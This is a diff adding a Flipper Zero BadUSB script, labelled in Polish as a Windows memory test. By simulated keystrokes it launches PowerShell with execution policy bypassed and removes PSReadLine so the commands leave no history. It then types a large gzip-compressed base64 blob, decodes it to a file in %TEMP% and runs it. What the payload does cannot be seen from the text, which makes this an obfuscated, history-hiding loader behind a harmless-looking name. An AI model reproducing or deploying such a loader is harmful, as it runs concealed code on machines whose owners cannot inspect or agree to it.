@@ -1,0 +1,103 @@
+REM Test pamieci RAM Windows - Flipper Zero BadUSB
+REM Wygenerowano z win_memtest.ps1 (2026-12-16)
+REM Wymaga: Windows 10/11, uklad klawiatury Polski (programisty) albo US
+DELAY 1000
+GUI r
+DELAY 1000
+STRING powershell -NoProfile -NoExit -ExecutionPolicy Bypass
+ENTER
+DELAY 3000
+STRING Remove-Module PSReadLine -ErrorAction SilentlyContinue; $b=''
+ENTER
+DELAY 500
+STRING $b+='H4sIAAAAAAACA61Y8XPauBL+nb9iJ8cceF5MQtrcD3R6d4TQlteQMIG+NpfmXYWtJAJb4iw71M7x'
+ENTER
+STRING $b+='v79PkiGQ0rTzrswkY1vS7urb3U+7+ole/shf5SeiuZB/xjxOuU4bM90kn8wjzVgseCDovN2n+rFg'
+ENTER
+STRING $b+='N1LpNJ+y1YDOdcrjjN4LGaq59lpGGNFMTVmRTTjFKsyi3K4XNM+lmAoMzpKCh1IEt1aLmlNBYSG4'
+ENTER
+STRING $b+='xDDbJUhXSzHpXPAkLLgUGc0iJo1MZ1lS5CQZtM9kHlOWZMGtgk1mYn3CphSHOrjloeckQWuiZsqu'
+ENTER
+STRING $b+='T7CeJWmDBsrICgRfLic9TfIZhCup5lLwXSr4OKdCjVlQ5IHbQMNIfJ/H7IZRNkuYmSiJhbGQQqcJ'
+ENTER
+STRING $b+='S1XCgJ9msdGpBSnCDFJTyWN61+7Y9VBdsKmSgdtaprM5Iz1XE+yyVDHKoylmSQbI2sNOr9daoozV'
+ENTER
+STRING $b+='c54Mb3kU0WGjSbAtZXahoDEv6OisT4BAUft02DOyfmy4VLtJopJ2kAolBwm/5gmXAaeXVOsomQqZ'
+ENTER
+STRING $b+='8VqlOkjUDYDWmxOGIuIyjfKHiZWq0O0wxmD9csiDLBFp3hgkQgZixqJGuePVh6snJvVCyMbIVav1'
+ENTER
+STRING $b+='mqedLIHatO55jZ7uyXMV8XqF6In1R5mIUjcTItrrDvUq4prqvlQpOXs9uoew9xDE/TfICaqN1vNl'
+ENTER
+STRING $b+='/s3wWIU2zU1oIEBMaNTIf6USfpOoTIYdFamELuBlNYeyNMmtUqKhCV8fCAcAGCsA6oClt5CJsNAm'
+ENTER
+STRING $b+='LBr8Myf/PzwZ03km25i05jOsVzPy28lNFgOhE5hFv9etZKKaf6og+Roya7t4634GXtbTKhJBbr4d'
+ENTER
+STRING $b+='5TOmtR09Vd3PIrWPr9yKem3nfn+xg41cU3Uw7Kg4ZjI05nmeVbGO2dClG3KfRQxAIOuQyw6O+gZk'
+ENTER
+STRING $b+='XoNGyowoUApyAtkTTyULtiH2OuFcQteCApaCY+6/0Ht00j5u0TgBTRQ3KjRE8uArwbZ4C4SVzJlU'
+ENTER
+STRING $b+='2/Sd89BqOOexuuN+D4RI/gm0JSyyftnEwQpAOmy65FFiGPPxl/A0S2RlUalY71PV2N9412ucszn+'
+ENTER
+STRING $b+='u8AdiTSy2TV6RNm1BwgWlfX9v3xJj+eCI7Zs7f0tFlUq15l0Zg5ANJP6JZAR8uaqOuJTnbpUcPbN'
+ENTER
+STRING $b+='b7EPZDK2oV0aveV5+46JiI0jjpl0eadEeLU24ZyzEJPq1TTJMGOxbjNR3Qw7q5fa/NgO1/57mY7y'
+ENTER
+STRING $b+='i6sa0FnZ94fjVOj5kc6AK0Ci/v/9o/7Z8buTCyNhww21jTf/V5gvJM4m5DuTyzN2i1c6OZOVKo5W'
+ENTER
+STRING $b+='Da//XgfZ+R0R98xSw7OIimcHfw5ucy0CFvUBBHzz5Aa9SjXNZ7mRdk8H+yaWjo/Pay/ooFk+H5iX'
+ENTER
+STRING $b+='5+XLM/PyS/nyHC/PliOH5uXQvJwM7Cugu4b1DA6rV2MSkqzdLmaqKWZazZeXQqZX1bgx7B/1zobO'
+ENTER
+STRING $b+='5lE+41dm2h2mGf7FOCy+FjdZwsNOpILpcMZxxJvE2D6EYOKR5m5C+WWTt+s1ZO79/q7f/GVB983d'
+ENTER
+STRING $b+='Zwt6fYQvB3jDc3+0p/H2HG+HC0dqceOY34mAn6jA0MMuXSIgb00kGw9ZI9mMBThiaI+ar4+8XewR'
+ENTER
+STRING $b+='f3e7JcXuVM2kPoqZaxYgv3ni7TRGiYjrmOoGByD40ywerw15iPOqzmJmjkrn/L+pz5mGAP9sPOFB'
+ENTER
+STRING $b+='SivF/jCLvQb+VapzAXo1a7aHCXJhliE7hraQ+0aYNEYK0bkZWfZktIYZPzxGNmEFj1sA2MJaD5Ut'
+ENTER
+STRING $b+='2DiF4PuydsRos3XaNBM8i/AjPO2el0jWy/24d+8fZ+b7i9Pe2963M3OwrFld+ZljK2XBSg4576t5'
+ENTER
+STRING $b+='yu9WWQrIu3eA1J7ZAP0N07epYUaTdyfq5pTFrkyyIpFLOInvRMiT5UBfBCgp1bUVZWoW3zlhWZqL'
+ENTER
+STRING $b+='QPvnXGdRqg35f7IR5/fZZ6tW0+G3eOChzOF3yKhMpo+8apxqD86yQzCIjPOIJlwXKGZdJQ3iYhIY'
+ENTER
+STRING $b+='sWisVpU9ymjDbaiNUK+ayUrm3iZBcEsQ/M7Rg56L1H1u9EKvPMabB/vNLXF2v9/K8fP7fT8M6c2b'
+ENTER
+STRING $b+='VhwvSkMBL5BannUuh3ljJGLegd7U8Mf2EsJShdV48N0a31+8Pb8YndHRSff4ggbtfq/b6dkCQsEO'
+ENTER
+STRING $b+='NBgmjNDx5N9nx3lJWEQhv2Zw63cbUoQsMb0FuK+5aBk+26Jxlyy2SKu64R3e6KOgZDfc2yFfo59I'
+ENTER
+STRING $b+='aedT8tsnueNd7l/ZbDNlycKl/DJAyMdZaryGORBGPv/LYvZliQxjO4gHFvFJC2EwicXEdIWRKpZ9'
+ENTER
+STRING $b+='4rLxemGDK5sgrPBtwsMcp7patmMSEooATVMxVaEJoyfr5kcW/JvryFU8E1sCqXCa8ECZcP3QH+x1'
+ENTER
+STRING $b+='PwzOwDPaVIMozl2MozpE6M5tcYiIDFWc60jmeJyTOa/23nVf9Z4wAixVHQehYeGfCQ88FKkt0fe4'
+ENTER
+STRING $b+='zGKq3Y+VSuObBD46+LUqsyhCLEwUkmEH4FeqBTO9r6kKzBltRS2rILNS878y02F91P/6eI8uPgQb'
+ENTER
+STRING $b+='fFzUnJvW1n7pkdq2JsbiMskKWlcLDMpum6832/zpXf8TbgY7j7rD0Te42VpsTjTEO9I8RyGKTrqY'
+ENTER
+STRING $b+='51OwavPQf7ZPqOUz5EoYZQWfuIuD0D6KSGlX/XrmMiAMCqZd4FlaC3FECb5lf8csmb5OWL5hSFbk'
+ENTER
+STRING $b+='cxbQtDxP2Qt61UR4oIeYmhuGInatBerkMapaVWh0FCZ2QQ6hmkbMnC0TXeS7NBXRlBH6kkJIhGJX'
+ENTER
+STRING $b+='B67/gPzG91rzcLWxvDNYOs3sCY1WErPIbFK4uxqTZnPBwtKrVJSXNTx+UuXDcfFFmK2G6rZpoNof'
+ENTER
+STRING $b+='yxnB5t3SEzc5v9Flund6VfPMIVTW9i82OzleGGiZbOC0dN2SZalHabaeJUi3MkeQbn/TWZb6p8i4'
+ENTER
+STRING $b+='0uTqSXs46n7ojTpnx13yEe373pcd5I7rIA1SGfhMWVCLzQ1mVC9tgEsVGHJdMvJ7dekE+ikgqbW8'
+ENTER
+STRING $b+='str5eou5wqBsDOlxOevyYc0ZX2+QkZ6lOOvG0kvvSviDFReTieZi5QoLxs+kb7MUcSUdvgntpYRU'
+ENTER
+STRING $b+='2wuodu6u17ZeIaLmjTKQ/3I17THvMQct1xfMSNQNbHomdEEqneMzd/dcDWpDlNmhAW5NHNrBsuTf'
+ENTER
+STRING $b+='BgxoQUmb1suwm4wjgVzM4/JaECljLwalWIUi9iG/72bQ9KL/A3eallmdFQAA'
+ENTER
+REM Dekodowanie do %TEMP%, weryfikacja sumy kontrolnej i uruchomienie
+STRING $f="$env:TEMP\win_memtest.ps1"; $g=[IO.Compression.GZipStream]::new([IO.MemoryStream]::new(
+STRING [Convert]::FromBase64String($b)),[IO.Compression.CompressionMode]::Decompress); 
+STRING $o=[IO.File]::Create($f); $g.CopyTo($o); $o.Close(); 
+STRING if((Get-FileHash $f).Hash -eq '3405d51a2c4d52daf0c32d186d9d7827f3a8412dd35af3989c0b681c9596b580'){cls; & $f}
+STRING else{'BLAD: plik uszkodzony przy wpisywaniu - uruchom ponownie'}
+ENTER
